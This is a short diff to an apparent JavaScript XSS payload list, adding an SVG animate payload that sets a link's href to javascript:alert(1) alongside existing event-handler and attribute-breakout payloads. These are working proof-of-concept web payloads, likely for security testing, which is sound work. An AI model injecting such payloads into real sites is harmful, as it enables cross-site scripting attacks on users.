@@ -7,6 +7,7 @@ const payloads = {
     '<svg onload=alert(1)>',
     '<details open ontoggle=alert(1)>',
     '<marquee onstart=alert(1)>',
+    '<svg><a><animate attributeName=href values=javascript:alert(1) /><text x=20 y=20>Click</text></a></svg>',
   ],
   attribute: [
     '"><img src=x onerror=alert(1)>',
